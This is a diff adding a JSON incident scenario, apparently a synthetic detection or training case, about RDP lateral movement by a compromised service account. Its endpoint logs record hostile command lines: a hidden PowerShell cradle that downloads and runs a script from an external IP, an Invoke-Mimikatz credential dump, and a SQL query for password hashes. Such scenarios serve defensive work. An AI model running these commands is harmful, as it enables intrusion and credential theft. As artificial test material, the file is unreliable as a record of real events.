@@ -1,0 +1,55 @@
+{
+  "meta": {
+    "id": "02_lateral_movement",
+    "name": "Lateral Movement via RDP",
+    "description": "A compromised internal host establishes RDP connections to high-value servers, with anomalous process execution on the destination hosts.",
+    "mitre_techniques": ["T1021.001", "T1570", "T1059.001"],
+    "severity": "high"
+  },
+  "alert": {
+    "id": "alert-002",
+    "type": "Anomalous RDP Lateral Movement Detected",
+    "severity": "high",
+    "source_ip": "10.10.2.88",
+    "target_user": "svc_backup",
+    "target_host": "CORP-SQL01",
+    "timestamp": "2025-03-18T14:32:11Z",
+    "scenario_id": "02_lateral_movement"
+  },
+  "auth_logs": [
+    {"timestamp": "2025-03-18T13:55:22Z", "source_ip": "10.10.2.88", "username": "svc_backup", "target_host": "CORP-FILE01", "event_type": "success", "failure_reason": null, "logon_type": "RemoteInteractive"},
+    {"timestamp": "2025-03-18T14:02:44Z", "source_ip": "10.10.2.88", "username": "svc_backup", "target_host": "CORP-APP01", "event_type": "success", "failure_reason": null, "logon_type": "RemoteInteractive"},
+    {"timestamp": "2025-03-18T14:15:09Z", "source_ip": "10.10.2.88", "username": "svc_backup", "target_host": "CORP-SQL01", "event_type": "success", "failure_reason": null, "logon_type": "RemoteInteractive"},
+    {"timestamp": "2025-03-18T14:32:11Z", "source_ip": "10.10.2.88", "username": "svc_backup", "target_host": "CORP-DC01", "event_type": "success", "failure_reason": null, "logon_type": "RemoteInteractive"},
+    {"timestamp": "2025-03-18T13:40:01Z", "source_ip": "185.234.219.12", "username": "svc_backup", "target_host": "CORP-WEB01", "event_type": "success", "failure_reason": null, "logon_type": "Network"}
+  ],
+  "network_logs": [
+    {"timestamp": "2025-03-18T13:55:20Z", "source_ip": "10.10.2.88", "dest_ip": "10.10.3.15", "dest_port": 3389, "protocol": "TCP", "bytes_sent": 15200, "bytes_received": 98400, "connection_count": 1, "duration_seconds": 412},
+    {"timestamp": "2025-03-18T14:02:42Z", "source_ip": "10.10.2.88", "dest_ip": "10.10.3.22", "dest_port": 3389, "protocol": "TCP", "bytes_sent": 24100, "bytes_received": 187500, "connection_count": 1, "duration_seconds": 742},
+    {"timestamp": "2025-03-18T14:15:07Z", "source_ip": "10.10.2.88", "dest_ip": "10.10.0.10", "dest_port": 3389, "protocol": "TCP", "bytes_sent": 98400, "bytes_received": 2145000, "connection_count": 1, "duration_seconds": 1028},
+    {"timestamp": "2025-03-18T14:32:09Z", "source_ip": "10.10.2.88", "dest_ip": "10.10.0.5", "dest_port": 3389, "protocol": "TCP", "bytes_sent": 12100, "bytes_received": 45200, "connection_count": 1, "duration_seconds": 311},
+    {"timestamp": "2025-03-18T13:39:55Z", "source_ip": "185.234.219.12", "dest_ip": "10.10.2.88", "dest_port": 445, "protocol": "TCP", "bytes_sent": 4400, "bytes_received": 18900, "connection_count": 3, "duration_seconds": 28}
+  ],
+  "endpoint_logs": [
+    {"timestamp": "2025-03-18T14:03:10Z", "hostname": "CORP-APP01", "username": "svc_backup", "event_type": "process_creation", "process_name": "cmd.exe", "parent_process": "rdpclip.exe", "command_line": "cmd.exe", "pid": 2201, "parent_pid": 2188},
+    {"timestamp": "2025-03-18T14:03:45Z", "hostname": "CORP-APP01", "username": "svc_backup", "event_type": "process_creation", "process_name": "powershell.exe", "parent_process": "cmd.exe", "command_line": "powershell -nop -w hidden -c IEX(New-Object Net.WebClient).downloadstring('http://185.234.219.12/stage2.ps1')", "pid": 2215, "parent_pid": 2201},
+    {"timestamp": "2025-03-18T14:04:02Z", "hostname": "CORP-APP01", "username": "svc_backup", "event_type": "file_write", "process_name": "powershell.exe", "file_path": "C:\\Windows\\Temp\\srv_mon.exe", "pid": 2215, "parent_pid": 2201},
+    {"timestamp": "2025-03-18T14:15:30Z", "hostname": "CORP-SQL01", "username": "svc_backup", "event_type": "process_creation", "process_name": "powershell.exe", "parent_process": "rdpclip.exe", "command_line": "powershell -ep bypass -c Invoke-Mimikatz -DumpCreds", "pid": 3302, "parent_pid": 3290},
+    {"timestamp": "2025-03-18T14:16:15Z", "hostname": "CORP-SQL01", "username": "svc_backup", "event_type": "process_creation", "process_name": "sqlcmd.exe", "parent_process": "powershell.exe", "command_line": "sqlcmd -Q \"SELECT name, password_hash FROM sys.sql_logins\"", "pid": 3320, "parent_pid": 3302}
+  ],
+  "users": {
+    "svc_backup": {
+      "username": "svc_backup",
+      "full_name": "Backup Service Account",
+      "department": "IT Operations",
+      "role": "Service Account",
+      "typical_hours": "02:00-04:00 daily (backup window)",
+      "normal_locations": ["10.10.4.100"],
+      "admin_privileges": true,
+      "domain_admin": false,
+      "recent_access_changes": "Added to local Administrators on CORP-APP01 2025-03-10",
+      "mfa_enrolled": false,
+      "last_password_change": "2024-06-01T00:00:00Z"
+    }
+  }
+}
